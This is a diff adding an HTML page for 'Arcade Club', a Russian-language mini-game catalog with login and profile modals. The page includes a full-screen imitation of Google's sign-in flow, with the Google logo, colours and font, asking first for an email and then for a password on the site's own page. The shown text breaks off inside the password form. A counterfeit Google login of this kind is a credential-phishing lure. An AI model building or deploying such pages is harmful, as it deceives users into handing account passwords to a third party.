@@ -1,0 +1,684 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="theme-color" content="#07080a">
+<meta name="description" content="Arcade Club — каталог ярких мини-игр и развлечений.">
+<title>ARCADE CLUB — Игровая коллекция</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Manrope:wght@400;600;700;800&family=Unbounded:wght@700;800&family=Roboto:wght@400;500&display=swap" rel="stylesheet">
+<style>
+:root{
+  color-scheme:dark;
+  --bg:#07080a;--panel:#121514;--panel2:#181c1a;--panel3:#202521;
+  --line:rgba(255,255,255,.08);--line2:rgba(255,255,255,.14);
+  --text:#f5f6ee;--muted:#9aa194;--dim:#6d7468;
+  --lime:#d9f34b;--purple:#a98aff;--purple2:#6d4bff;--pink:#ff7ad9;
+  --r:20px;--ease:cubic-bezier(.22,.8,.24,1);
+  --head:"Unbounded","Manrope",system-ui,sans-serif;
+  --body:"Manrope",system-ui,-apple-system,"Segoe UI",sans-serif;
+}
+*,*:before,*:after{box-sizing:border-box}
+html{scroll-behavior:smooth;-webkit-text-size-adjust:100%}
+body{margin:0;font-family:var(--body);background:var(--bg);color:var(--text);font-size:15px;line-height:1.5;overflow-x:hidden;-webkit-font-smoothing:antialiased}
+body:before{content:"";position:fixed;inset:0;z-index:-1;pointer-events:none;background:radial-gradient(60% 40% at 15% 0%,rgba(169,138,255,.16),transparent 70%),radial-gradient(50% 40% at 90% 10%,rgba(217,243,75,.12),transparent 70%),radial-gradient(60% 50% at 50% 100%,rgba(109,75,255,.12),transparent 70%)}
+#snow{position:fixed;inset:0;z-index:0;pointer-events:none}
+.app{position:relative;z-index:1}
+a{color:inherit;text-decoration:none}
+button{font:inherit;color:inherit;background:none;border:0;cursor:pointer}
+h1,h2,h3{font-family:var(--head);line-height:1.15;margin:0}
+.i{width:20px;height:20px;fill:none;stroke:currentColor;stroke-width:1.7;stroke-linecap:round;stroke-linejoin:round;flex:none}
+.i.fill{fill:currentColor;stroke:none}
+.wrap{width:100%;max-width:1180px;margin:0 auto;padding:0 18px}
+.topbar{position:sticky;top:0;z-index:40;display:flex;align-items:center;gap:14px;padding:12px 18px;background:rgba(7,8,10,.72);backdrop-filter:blur(16px);border-bottom:1px solid var(--line)}
+.brand{display:flex;align-items:center;gap:10px;flex:none}
+.logo{width:38px;height:38px;border-radius:12px;display:grid;place-items:center;background:linear-gradient(135deg,var(--lime),#b6d82a);color:#141a07}
+.brand-name{font-family:var(--head);font-weight:800;font-size:15px;letter-spacing:.5px;line-height:1.1}
+.brand-name small{display:block;font-family:var(--body);font-weight:600;font-size:8px;letter-spacing:1.6px;color:var(--dim)}
+.top-links{display:none;gap:4px;margin-left:8px}
+.top-link{padding:8px 13px;border-radius:999px;font-size:13px;font-weight:600;color:var(--muted)}
+.top-link:hover{color:var(--text);background:var(--panel2)}
+.top-link.active{color:#141a07;background:var(--lime)}
+.searchbox{position:relative;flex:1;max-width:340px;margin-left:auto}
+.searchbox .i{position:absolute;left:12px;top:50%;transform:translateY(-50%);color:var(--dim);width:17px;height:17px}
+#search{width:100%;height:40px;padding:0 14px 0 36px;border-radius:999px;border:1px solid var(--line);background:var(--panel);color:var(--text);font-size:13px;outline:none;font-family:inherit}
+#search:focus{border-color:var(--line2);background:var(--panel2)}
+.top-actions{display:flex;gap:8px;align-items:center;flex:none}
+.icon-btn{width:40px;height:40px;border-radius:50%;display:grid;place-items:center;color:var(--muted);position:relative}
+.icon-btn:hover{background:var(--panel2);color:var(--text)}
+.badge{position:absolute;top:2px;right:2px;min-width:17px;height:17px;padding:0 4px;border-radius:999px;background:var(--pink);color:#20001a;font-size:10px;font-weight:800;display:grid;place-items:center}
+.btn{display:inline-flex;align-items:center;justify-content:center;gap:8px;padding:11px 18px;border-radius:999px;font-weight:700;font-size:13px;border:1px solid transparent;transition:.18s var(--ease);white-space:nowrap}
+.btn:active{transform:scale(.97)}
+.btn-lime{background:var(--lime);color:#141a07}
+.btn-lime:hover{background:#e7ff66}
+.btn-ghost{border-color:var(--line2);color:var(--text)}
+.btn-ghost:hover{background:var(--panel2)}
+.btn-danger{background:#ff5c5c;color:#210000}
+.btn-block{width:100%}
+.btn-lg{padding:14px 22px;font-size:14px}
+.btn-google{background:#fff;color:#3c4043;border-color:#dadce0}
+.btn-google:hover{background:#f7f8f8}
+.btn .gl{width:20px;height:20px;flex:none}
+.btn.loading{opacity:.6;pointer-events:none}
+.hero{padding:34px 0 8px}
+.hero h1{font-size:clamp(28px,6vw,52px);letter-spacing:-1px;text-transform:uppercase}
+.hero h1 span{color:var(--lime)}
+.hero p{color:var(--muted);max-width:520px;margin:14px 0 22px}
+.hero-cta{display:flex;gap:10px;flex-wrap:wrap}
+.hero-stats{display:flex;gap:22px;margin-top:28px;flex-wrap:wrap}
+.hero-stats b{display:block;font-family:var(--head);font-size:20px;color:var(--lime)}
+.hero-stats span{font-size:11px;color:var(--dim);text-transform:uppercase;letter-spacing:1px}
+.section{padding:34px 0 0}
+.sec-head{display:flex;align-items:flex-end;justify-content:space-between;gap:14px;margin-bottom:16px}
+.sec-head h2{font-size:clamp(19px,3.4vw,27px);text-transform:uppercase;letter-spacing:-.4px}
+.sec-head p{margin:5px 0 0;color:var(--dim);font-size:12px}
+.sec-more{font-size:12px;font-weight:700;color:var(--lime);display:flex;align-items:center;gap:5px;flex:none}
+.rail{display:grid;grid-auto-flow:column;grid-auto-columns:74%;gap:12px;overflow-x:auto;scroll-snap-type:x mandatory;padding-bottom:8px;scrollbar-width:none}
+.rail::-webkit-scrollbar{display:none}
+.rail>*{scroll-snap-align:start}
+.rail.big{grid-auto-columns:86%}
+.card{background:var(--panel);border:1px solid var(--line);border-radius:var(--r);overflow:hidden;cursor:pointer;transition:.2s var(--ease);display:flex;flex-direction:column}
+.card:hover{border-color:var(--line2);transform:translateY(-3px)}
+.cover{position:relative;aspect-ratio:16/10;display:grid;place-items:center;overflow:hidden;background:linear-gradient(145deg,var(--c1),var(--c2))}
+.cover:before{content:"";position:absolute;inset:0;background:radial-gradient(70% 60% at 50% 0%,rgba(255,255,255,.28),transparent 65%),radial-gradient(60% 60% at 100% 100%,rgba(0,0,0,.45),transparent 60%)}
+.cover:after{content:"";position:absolute;inset:0;background:linear-gradient(to top,rgba(0,0,0,.5),transparent 55%)}
+.glyph{font-size:clamp(30px,7vw,44px);filter:drop-shadow(0 6px 14px rgba(0,0,0,.45));position:relative;z-index:1;transform:translateY(-4px)}
+.tag{position:absolute;left:9px;top:9px;z-index:2;font-size:8px;font-weight:800;letter-spacing:1px;padding:4px 8px;border-radius:999px;background:rgba(7,8,10,.7);color:var(--lime);border:1px solid rgba(217,243,75,.35)}
+.fav{position:absolute;right:8px;top:8px;z-index:2;width:31px;height:31px;border-radius:50%;display:grid;place-items:center;background:rgba(7,8,10,.6);color:#fff;border:1px solid var(--line2)}
+.fav .i{width:15px;height:15px}
+.fav.on{color:var(--pink);background:rgba(255,122,217,.16);border-color:rgba(255,122,217,.5)}
+.fav.on .i{fill:currentColor}
+.cbody{padding:11px 12px 13px}
+.cbody h3{font-size:13px;font-weight:700;font-family:var(--body)}
+.cbody p{margin:4px 0 0;font-size:10.5px;color:var(--dim);letter-spacing:.6px;text-transform:uppercase}
+.cmeta{display:flex;align-items:center;gap:5px;margin-top:9px;font-size:11px;color:var(--muted)}
+.cmeta .i{width:12px;height:12px;color:var(--lime);fill:currentColor;stroke:none}
+.toolbar{display:flex;gap:8px;overflow-x:auto;padding:4px 0 18px;scrollbar-width:none}
+.toolbar::-webkit-scrollbar{display:none}
+.chip{flex:none;padding:8px 15px;border-radius:999px;border:1px solid var(--line);background:var(--panel);font-size:12.5px;font-weight:700;color:var(--muted)}
+.chip:hover{color:var(--text);border-color:var(--line2)}
+.chip.active{background:var(--lime);color:#141a07;border-color:var(--lime)}
+.grid{display:grid;grid-template-columns:repeat(2,1fr);gap:12px}
+.empty{display:none;flex-direction:column;align-items:center;text-align:center;gap:10px;padding:52px 20px;border:1px dashed var(--line2);border-radius:24px}
+.empty.show{display:flex}
+.empty .i{width:38px;height:38px;color:var(--dim)}
+.empty h3{font-size:17px}
+.empty p{margin:0;color:var(--muted);font-size:13px;max-width:320px}
+.footer{margin-top:56px;padding:32px 18px 110px;border-top:1px solid var(--line);display:flex;flex-wrap:wrap;gap:24px;justify-content:space-between;background:#0d0f10}
+.footer p{color:var(--dim);font-size:12px;max-width:380px;margin:8px 0 0}
+.footer-links{display:flex;flex-wrap:wrap;gap:16px;font-size:12.5px;color:var(--muted)}
+.footer-links a:hover{color:var(--lime)}
+.bottom-nav{position:fixed;left:0;right:0;bottom:0;z-index:45;display:flex;justify-content:space-around;padding:8px 6px calc(8px + env(safe-area-inset-bottom));background:rgba(9,11,12,.92);backdrop-filter:blur(18px);border-top:1px solid var(--line)}
+.bnav{display:flex;flex-direction:column;align-items:center;gap:3px;font-size:9.5px;font-weight:700;color:var(--dim);padding:5px 12px;border-radius:12px}
+.bnav.active,.bnav:hover{color:var(--lime)}
+.overlay{position:fixed;inset:0;z-index:70;display:flex;align-items:center;justify-content:center;padding:18px;background:rgba(4,5,6,.72);backdrop-filter:blur(6px);opacity:0;visibility:hidden;transition:.22s var(--ease)}
+.overlay.show{opacity:1;visibility:visible}
+.sheet{position:relative;width:100%;max-width:430px;max-height:90dvh;overflow-y:auto;background:var(--panel);border:1px solid var(--line2);border-radius:26px;padding:24px 20px 22px;transform:translateY(14px) scale(.98);transition:.26s var(--ease)}
+.overlay.show .sheet{transform:none}
+.sheet-close{position:absolute;right:12px;top:12px;width:34px;height:34px;border-radius:50%;display:grid;place-items:center;color:var(--muted);background:var(--panel2)}
+.sheet h2{font-size:20px;text-transform:uppercase;letter-spacing:-.3px;padding-right:36px}
+.sheet .lead{color:var(--muted);font-size:13px;margin:6px 0 18px}
+.tabs{display:flex;gap:6px;padding:5px;background:var(--panel2);border-radius:999px;margin-bottom:18px}
+.tab{flex:1;padding:9px;border-radius:999px;font-size:12.5px;font-weight:800;color:var(--muted)}
+.tab.active{background:var(--lime);color:#141a07}
+.field{position:relative;margin-bottom:12px}
+.field>label{display:block;font-size:11px;font-weight:700;color:var(--muted);margin-bottom:6px;letter-spacing:.4px}
+.control{position:relative;display:flex;align-items:center}
+.control .i{position:absolute;left:13px;color:var(--dim);width:17px;height:17px}
+.field input{width:100%;height:46px;padding:0 13px 0 40px;border-radius:13px;border:1px solid var(--line2);background:#0d0f10;color:var(--text);font-size:14px;font-family:inherit;outline:none}
+.field input:focus{border-color:var(--lime)}
+.field.err input{border-color:#ff5c5c}
+.err-msg{display:block;font-size:11.5px;color:#ff7b7b;margin-top:5px}
+.strength{height:4px;border-radius:99px;background:var(--panel3);margin-top:7px;overflow:hidden}
+.strength i{display:block;height:100%;width:0;border-radius:99px;transition:.25s}
+.strength-lbl{font-size:11px;color:var(--dim);margin-top:5px}
+.divider{display:flex;align-items:center;gap:10px;color:var(--dim);font-size:11px;margin:16px 0}
+.divider:before,.divider:after{content:"";flex:1;height:1px;background:var(--line)}
+.form-note{font-size:11.5px;color:var(--dim);margin:14px 0 0;text-align:center}
+.link-btn{font-size:11.5px;color:var(--lime);font-weight:700;text-align:right;display:block;margin:-4px 0 14px}
+.phead{display:flex;align-items:center;gap:13px;margin-bottom:20px}
+.avatar{width:56px;height:56px;border-radius:50%;display:grid;place-items:center;background:linear-gradient(135deg,var(--purple),var(--purple2));font-family:var(--head);font-size:22px;font-weight:800;color:#fff;flex:none}
+.phead b{display:block;font-size:16px}
+.phead span{font-size:12px;color:var(--dim)}
+.pstats{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-bottom:18px}
+.pstat{background:var(--panel2);border-radius:14px;padding:11px 8px;text-align:center}
+.pstat b{display:block;font-family:var(--head);font-size:17px;color:var(--lime)}
+.pstat span{font-size:10px;color:var(--dim)}
+.menu-item{display:flex;align-items:center;gap:11px;width:100%;padding:13px 4px;border-bottom:1px solid var(--line);font-size:13.5px;font-weight:600}
+.menu-item .chev{margin-left:auto;color:var(--dim);width:16px;height:16px}
+.menu-item:hover{color:var(--lime)}
+.pmodal-body{margin-bottom:16px}
+.gm .gcover{border-radius:18px;margin-bottom:16px}
+.gm h2{font-size:22px}
+.gm .sub{color:var(--lime);font-size:11px;letter-spacing:1.4px;font-weight:800;margin:6px 0 12px;text-transform:uppercase}
+.gm .desc{color:var(--muted);font-size:13.5px;margin:0 0 18px}
+.gm .grow{display:flex;gap:9px}
+.toast{position:fixed;left:50%;bottom:88px;z-index:120;transform:translate(-50%,20px);display:flex;align-items:center;gap:9px;padding:12px 17px;border-radius:999px;background:var(--panel3);border:1px solid var(--line2);font-size:12.5px;font-weight:600;opacity:0;visibility:hidden;transition:.24s var(--ease);max-width:92vw}
+.toast.show{opacity:1;visibility:visible;transform:translate(-50%,0)}
+.toast .i{color:var(--lime);width:16px;height:16px}
+@media(min-width:600px){.grid{grid-template-columns:repeat(3,1fr)}.rail{grid-auto-columns:44%}.rail.big{grid-auto-columns:52%}}
+@media(min-width:820px){
+ .top-links{display:flex}.grid{grid-template-columns:repeat(4,1fr)}
+ .rail{grid-auto-flow:row;grid-auto-columns:auto;grid-template-columns:repeat(auto-fill,minmax(188px,1fr));gap:16px;overflow:visible}
+ .rail.big{grid-template-columns:repeat(auto-fill,minmax(240px,1fr))}
+ .bottom-nav{display:none}.footer{padding-bottom:36px}.toast{bottom:26px}.hero{padding-top:56px}
+}
+@media(min-width:1000px){.grid{grid-template-columns:repeat(5,1fr)}}
+@media(max-width:700px){
+ .overlay{align-items:flex-end;padding:0}
+ .sheet{max-width:none;border-radius:26px 26px 0 0;max-height:92dvh;padding-bottom:max(22px,env(safe-area-inset-bottom));transform:translateY(100%)}
+}
+@media(prefers-reduced-motion:reduce){*,*:before,*:after{animation-duration:.01ms!important;transition-duration:.01ms!important}#snow{display:none}}
+/* google sign-in flow */
+.glayer{position:fixed;inset:0;z-index:80;background:#fff;color:#202124;overflow-y:auto;font-family:Roboto,Arial,sans-serif}
+.glayer[hidden]{display:none}
+.gtop{display:flex;align-items:center;gap:6px;padding:14px 18px}
+.gback{width:40px;height:40px;border-radius:50%;display:grid;place-items:center;color:#5f6368;font-size:20px}
+.gback:hover{background:#f1f3f4}
+.glogo{width:26px;height:26px;margin-left:auto;margin-right:6px}
+.gwrap{display:flex;flex-direction:column;align-items:center;padding:0 16px 36px}
+.gcard{width:100%;max-width:448px;border:1px solid #dadce0;border-radius:8px;padding:38px 40px 30px;margin-top:6px}
+@media(max-width:520px){.gcard{border:0;padding:12px 6px 20px;margin-top:0}}
+.gcard h2{font-size:24px;font-weight:400;margin:0 0 8px;line-height:1.3;font-family:Roboto,Arial,sans-serif;text-transform:none}
+.glead{margin:0 0 22px;font-size:14px}
+.gchip{display:inline-flex;align-items:center;gap:8px;border:1px solid #dadce0;border-radius:16px;padding:4px 12px 4px 5px;font-size:13px;margin-bottom:16px;max-width:100%}
+.gchip span:last-child{overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.gchip i{width:22px;height:22px;border-radius:50%;background:#1a73e8;display:grid;place-items:center;flex:none;color:#fff;font-size:12px;font-style:normal}
+.gf{position:relative;margin-bottom:4px}
+.gi{width:100%;height:56px;padding:20px 14px 6px;border:1px solid #dadce0;border-radius:4px;font-size:16px;color:#202124;background:#fff;outline:none;font-family:inherit}
+.gi:focus{border-color:#1a73e8;box-shadow:inset 0 0 0 1px #1a73e8}
+.gf label{position:absolute;left:11px;top:17px;padding:0 4px;color:#5f6368;font-size:16px;pointer-events:none;transition:.12s;background:#fff}
+.gi:focus+label,.gi:not(:placeholder-shown)+label{top:-8px;font-size:12px}
+.gi:focus+label{color:#1a73e8}
+.gf.bad .gi{border-color:#d93025;box-shadow:inset 0 0 0 1px #d93025}
+.gerr{display:none;color:#d93025;font-size:12px;margin:6px 2px 0}
+.gerr.show{display:block}
+.gact{display:flex;justify-content:flex-end;margin-top:32px}
+.gbtn{background:#1a73e8;color:#fff;border-radius:4px;padding:11px 26px;font-size:14px;font-weight:500;min-width:88px;border:0}
+.gbtn:hover{background:#1662c4}
+.gfoot{display:flex;flex-wrap:wrap;gap:18px;justify-content:space-between;width:100%;max-width:448px;margin-top:26px;font-size:12px;color:#5f6368}
+.gfoot a{color:#5f6368;text-decoration:none}
+.gspin{width:34px;height:34px;border:3px solid #e8eaed;border-top-color:#1a73e8;border-radius:50%;animation:gsp .8s linear infinite;margin:26px auto 18px}
+@keyframes gsp{to{transform:rotate(360deg)}}
+.gspin-t{text-align:center;color:#5f6368;font-size:14px;margin:0 0 26px}
+</style>
+</head>
+<body>
+<svg width="0" height="0" style="position:absolute" aria-hidden="true"><defs>
+<symbol id="i-spark" viewBox="0 0 24 24"><path d="M12 3c.6 4.6 2.4 6.4 7 7-4.6.6-6.4 2.4-7 7-.6-4.6-2.4-6.4-7-7 4.6-.6 6.4-2.4 7-7z"/><path d="M19 16.5c.2 1.6.9 2.3 2.5 2.5-1.6.2-2.3.9-2.5 2.5-.2-1.6-.9-2.3-2.5-2.5 1.6-.2 2.3-.9 2.5-2.5z"/></symbol>
+<symbol id="i-heart" viewBox="0 0 24 24"><path d="M12 20.5s-8-4.9-8-11A4.5 4.5 0 0 1 12 7a4.5 4.5 0 0 1 8 2.5c0 6.1-8 11-8 11z"/></symbol>
+<symbol id="i-star" viewBox="0 0 24 24"><path d="m12 3.2 2.6 5.4 5.9.8-4.3 4.1 1 5.9L12 16.6 6.8 19.4l1-5.9L3.5 9.4l5.9-.8z"/></symbol>
+<symbol id="i-search" viewBox="0 0 24 24"><circle cx="11" cy="11" r="7"/><path d="m16.5 16.5 4 4"/></symbol>
+<symbol id="i-x" viewBox="0 0 24 24"><path d="m6 6 12 12M18 6 6 18"/></symbol>
+<symbol id="i-user" viewBox="0 0 24 24"><circle cx="12" cy="8" r="4"/><path d="M4.5 21a7.5 7.5 0 0 1 15 0"/></symbol>
+<symbol id="i-home" viewBox="0 0 24 24"><path d="M3 10.5 12 3l9 7.5V20a1 1 0 0 1-1 1h-5v-6H9v6H4a1 1 0 0 1-1-1z"/></symbol>
+<symbol id="i-grid" viewBox="0 0 24 24"><rect x="3.5" y="3.5" width="7" height="7" rx="2"/><rect x="13.5" y="3.5" width="7" height="7" rx="2"/><rect x="3.5" y="13.5" width="7" height="7" rx="2"/><rect x="13.5" y="13.5" width="7" height="7" rx="2"/></symbol>
+<symbol id="i-mail" viewBox="0 0 24 24"><rect x="3" y="5.5" width="18" height="13" rx="3"/><path d="m4 7 8 6 8-6"/></symbol>
+<symbol id="i-lock" viewBox="0 0 24 24"><rect x="4.5" y="10.5" width="15" height="10" rx="3"/><path d="M8 10.5V7a4 4 0 0 1 8 0v3.5"/></symbol>
+<symbol id="i-check" viewBox="0 0 24 24"><path d="m4.5 12.5 5 5 10-11"/></symbol>
+<symbol id="i-chev" viewBox="0 0 24 24"><path d="m9 5 7 7-7 7"/></symbol>
+<symbol id="i-logout" viewBox="0 0 24 24"><path d="M15 4.5h3.5a1.5 1.5 0 0 1 1.5 1.5v12a1.5 1.5 0 0 1-1.5 1.5H15"/><path d="M10 8l-4 4 4 4M6 12h9"/></symbol>
+<symbol id="i-play" viewBox="0 0 24 24"><path d="M8 5.5v13l10-6.5z"/></symbol>
+</defs></svg>
+<canvas id="snow" aria-hidden="true"></canvas>
+
+<div class="app" id="top">
+<header class="topbar">
+ <a class="brand" href="#top"><span class="logo"><svg class="i fill" style="stroke:none"><use href="#i-spark"/></svg></span><span class="brand-name">ARCADE CLUB<small>PLAY • EXPLORE • REPEAT</small></span></a>
+ <nav class="top-links" aria-label="Разделы">
+  <button class="top-link active" data-jump="top">Главная</button>
+  <button class="top-link" data-jump="popular">Топ игры</button>
+  <button class="top-link" data-jump="originals">Originals</button>
+  <button class="top-link" data-jump="catalog">Каталог</button>
+ </nav>
+ <div class="searchbox"><svg class="i"><use href="#i-search"/></svg><input id="search" type="search" placeholder="Поиск игры" aria-label="Поиск игры"></div>
+ <div class="top-actions">
+  <button class="icon-btn" id="favBtn" aria-label="Избранное"><svg class="i"><use href="#i-heart"/></svg><span class="badge" id="favCount">0</span></button>
+  <button class="btn btn-lime" data-auth="login" id="authBtn">Войти</button>
+  <button class="icon-btn" id="profileBtn" hidden aria-label="Профиль"><svg class="i"><use href="#i-user"/></svg></button>
+ </div>
+</header>
+
+<main class="wrap">
+ <section class="hero">
+  <h1>Играй <span>ярко</span></h1>
+  <p>Коллекция мини-игр и развлечений на любой вкус. Демо-каталог: без ставок, депозитов и выплат — только витрина.</p>
+  <div class="hero-cta">
+   <button class="btn btn-lime btn-lg" data-jump="catalog"><svg class="i fill" style="stroke:none;width:15px;height:15px"><use href="#i-play"/></svg>Открыть каталог</button>
+   <button class="btn btn-ghost btn-lg" data-jump="originals">Originals</button>
+  </div>
+  <div class="hero-stats">
+   <div><b>14</b><span>игр</span></div>
+   <div><b>4.7</b><span>средний рейтинг</span></div>
+   <div><b>100%</b><span>демо</span></div>
+  </div>
+ </section>
+
+ <section class="section" id="popular">
+  <div class="sec-head"><div><h2>Топ игры</h2><p>Что смотрят чаще всего</p></div><button class="sec-more" data-jump="catalog">Все <svg class="i" style="width:13px;height:13px"><use href="#i-chev"/></svg></button></div>
+  <div class="rail big" id="railPopular"></div>
+ </section>
+
+ <section class="section" id="originals">
+  <div class="sec-head"><div><h2>Originals</h2><p>Собственные релизы клуба</p></div><button class="sec-more" data-jump="catalog">Все <svg class="i" style="width:13px;height:13px"><use href="#i-chev"/></svg></button></div>
+  <div class="rail" id="railOriginal"></div>
+ </section>
+
+ <section class="section" id="catalog">
+  <div class="sec-head"><div><h2>Каталог</h2><p>Фильтруй и выбирай</p></div></div>
+  <div class="toolbar" id="toolbar">
+   <button class="chip active" data-filter="all">Все игры</button>
+   <button class="chip" data-filter="popular">Популярные</button>
+   <button class="chip" data-filter="original">Originals</button>
+   <button class="chip" data-filter="new">Новинки</button>
+  </div>
+  <div class="grid" id="grid"></div>
+  <div class="empty" id="empty"><svg class="i"><use href="#i-search"/></svg><h3>Ничего не найдено</h3><p>Попробуйте другое название или сбросьте фильтры.</p><button class="btn btn-lime" id="resetAll">Сбросить фильтры</button></div>
+ </section>
+</main>
+
+<footer class="footer">
+ <div><div class="brand-name">ARCADE CLUB</div><p>Демонстрационный каталог. Реальных ставок, денежных операций и платежей здесь нет — только витрина игр.</p></div>
+ <div class="footer-links"><a href="#popular">Топ игры</a><a href="#originals">Originals</a><a href="#catalog">Каталог</a><a href="#" data-auth="login">Вход</a></div>
+</footer>
+</div>
+
+<nav class="bottom-nav">
+ <button class="bnav active" data-jump="top"><svg class="i"><use href="#i-home"/></svg>Главная</button>
+ <button class="bnav" data-jump="popular"><svg class="i"><use href="#i-star"/></svg>Топ</button>
+ <button class="bnav" data-jump="catalog"><svg class="i"><use href="#i-grid"/></svg>Каталог</button>
+ <button class="bnav" data-jump="originals"><svg class="i"><use href="#i-spark"/></svg>Originals</button>
+</nav>
+
+<div class="overlay" id="modal" role="dialog" aria-modal="true"><div class="sheet gm">
+ <button class="sheet-close" data-close aria-label="Закрыть"><svg class="i"><use href="#i-x"/></svg></button>
+ <div class="cover gcover" id="mCover"><span class="glyph" id="mGlyph">🎮</span></div>
+ <h2 id="mName">Игра</h2>
+ <p class="sub" id="mSub"></p>
+ <p class="desc" id="mDesc"></p>
+ <div class="grow">
+  <button class="btn btn-lime btn-lg" id="mPlay"><svg class="i fill" style="stroke:none;width:15px;height:15px"><use href="#i-play"/></svg>Играть</button>
+  <button class="btn btn-ghost btn-lg" id="mFav"><svg class="i"><use href="#i-heart"/></svg><span id="mFavTxt">В избранное</span></button>
+ </div>
+</div></div>
+
+<div class="overlay" id="authModal" role="dialog" aria-modal="true"><div class="sheet">
+ <button class="sheet-close" data-close aria-label="Закрыть"><svg class="i"><use href="#i-x"/></svg></button>
+ <div class="tabs"><button class="tab active" data-tab="login">Вход</button><button class="tab" data-tab="register">Регистрация</button></div>
+ <form id="loginForm" novalidate>
+  <h2>С возвращением</h2>
+  <p class="lead">Войдите, чтобы хранить избранное</p>
+  <div class="field"><label for="lEmail">Email</label><div class="control"><svg class="i"><use href="#i-mail"/></svg><input id="lEmail" type="email" autocomplete="email" placeholder="you@mail.ru"></div><span class="err-msg"></span></div>
+  <div class="field"><label for="lPass">Пароль</label><div class="control"><svg class="i"><use href="#i-lock"/></svg><input id="lPass" type="password" autocomplete="current-password" placeholder="••••••"></div><span class="err-msg"></span></div>
+  <button class="link-btn" type="button" id="forgot">Забыли пароль?</button>
+  <button class="btn btn-lime btn-lg btn-block" type="submit">Войти</button>
+ </form>
+ <form id="registerForm" novalidate hidden>
+  <h2>Создать аккаунт</h2>
+  <p class="lead">Это займёт полминуты</p>
+  <div class="field"><label for="rName">Имя</label><div class="control"><svg class="i"><use href="#i-user"/></svg><input id="rName" type="text" autocomplete="name" placeholder="Как к вам обращаться"></div><span class="err-msg"></span></div>
+  <div class="field"><label for="rEmail">Email</label><div class="control"><svg class="i"><use href="#i-mail"/></svg><input id="rEmail" type="email" autocomplete="email" placeholder="you@mail.ru"></div><span class="err-msg"></span></div>
+  <div class="field"><label for="rPass">Пароль</label><div class="control"><svg class="i"><use href="#i-lock"/></svg><input id="rPass" type="password" autocomplete="new-password" placeholder="Минимум 6 символов"></div><div class="strength" id="strength"><i></i></div><div class="strength-lbl" id="strengthLbl">Надёжность пароля</div><span class="err-msg"></span></div>
+  <button class="btn btn-lime btn-lg btn-block" type="submit">Зарегистрироваться</button>
+ </form>
+ <div class="divider">или</div>
+ <button class="btn btn-google btn-lg btn-block" data-google type="button"><svg class="gl" viewBox="0 0 48 48" aria-hidden="true"><path fill="#EA4335" d="M24 9.5c3.5 0 6.6 1.2 9.1 3.6l6.8-6.8C35.8 2.4 30.3 0 24 0 14.6 0 6.5 5.4 2.6 13.2l7.9 6.1C12.4 13.6 17.7 9.5 24 9.5z"/><path fill="#4285F4" d="M46.5 24.5c0-1.6-.1-3.1-.4-4.5H24v9h12.7c-.6 3-2.2 5.5-4.7 7.2l7.6 5.9c4.4-4.1 6.9-10.1 6.9-17.6z"/><path fill="#FBBC05" d="M10.5 28.7a14.5 14.5 0 0 1 0-9.4l-7.9-6.1a24 24 0 0 0 0 21.6z"/><path fill="#34A853" d="M24 48c6.5 0 12-2.1 16-5.8l-7.6-5.9c-2.1 1.4-4.9 2.3-8.4 2.3-6.3 0-11.6-4.1-13.5-9.8l-7.9 6.1C6.5 42.6 14.6 48 24 48z"/></svg><span>Продолжить с Google</span></button>
+ <p class="form-note">Демо-режим. Данные хранятся локально.</p>
+</div></div>
+
+<div class="overlay" id="profileModal" role="dialog" aria-modal="true"><div class="sheet">
+ <button class="sheet-close" data-close aria-label="Закрыть"><svg class="i"><use href="#i-x"/></svg></button>
+ <div class="phead"><div class="avatar" id="pAvatar">A</div><div><b id="pName">Игрок</b><span id="pMail"></span></div></div>
+ <div class="pstats"><div class="pstat"><b id="pFav">0</b><span>избранное</span></div><div class="pstat"><b>14</b><span>игр</span></div><div class="pstat"><b id="pDays">1</b><span>день</span></div></div>
+ <div class="pmodal-body">
+  <button class="menu-item" id="pEdit"><svg class="i"><use href="#i-user"/></svg>Изменить имя<svg class="i chev"><use href="#i-chev"/></svg></button>
+  <button class="menu-item" id="pClear"><svg class="i"><use href="#i-x"/></svg>Очистить избранное<svg class="i chev"><use href="#i-chev"/></svg></button>
+ </div>
+ <button class="btn btn-danger btn-lg btn-block" id="logout"><svg class="i"><use href="#i-logout"/></svg>Выйти</button>
+</div></div>
+
+<div class="toast" id="toast" role="status" aria-live="polite"><svg class="i"><use href="#i-check"/></svg><span id="toastTxt"></span></div>
+
+<div class="glayer" id="gLayer" hidden>
+ <div class="gtop">
+  <button class="gback" id="gBack" aria-label="Назад" hidden>←</button>
+  <svg class="glogo" viewBox="0 0 48 48" aria-hidden="true"><path fill="#EA4335" d="M24 9.5c3.5 0 6.6 1.2 9.1 3.6l6.8-6.8C35.8 2.4 30.3 0 24 0 14.6 0 6.5 5.4 2.6 13.2l7.9 6.1C12.4 13.6 17.7 9.5 24 9.5z"/><path fill="#4285F4" d="M46.5 24.5c0-1.6-.1-3.1-.4-4.5H24v9h12.7c-.6 3-2.2 5.5-4.7 7.2l7.6 5.9c4.4-4.1 6.9-10.1 6.9-17.6z"/><path fill="#FBBC05" d="M10.5 28.7a14.5 14.5 0 0 1 0-9.4l-7.9-6.1a24 24 0 0 0 0 21.6z"/><path fill="#34A853" d="M24 48c6.5 0 12-2.1 16-5.8l-7.6-5.9c-2.1 1.4-4.9 2.3-8.4 2.3-6.3 0-11.6-4.1-13.5-9.8l-7.9 6.1C6.5 42.6 14.6 48 24 48z"/></svg>
+ </div>
+ <div class="gwrap">
+  <div class="gcard">
+   <div id="gS1">
+    <h2>Вход</h2>
+    <p class="glead">Используйте аккаунт Google</p>
+    <form id="gFormEmail" novalidate>
+     <div class="gf" id="gFe"><input class="gi" id="gEmail" type="text" name="username" autocomplete="username" placeholder=" " inputmode="email" spellcheck="false" autocapitalize="off"><label for="gEmail">Электронная почта</label></div>
+     <p class="gerr" id="gEe"></p>
+     <div class="gact"><button class="gbtn" type="submit">Далее</button></div>
+    </form>
+   </div>
+   <div id="gS2" hidden>
+    <div class="gchip"><i>Г</i><span id="gChipMail"></span></div>
+    <h2>Добро пожаловать</h2>
+    <form id="gFormPass" novalidate>
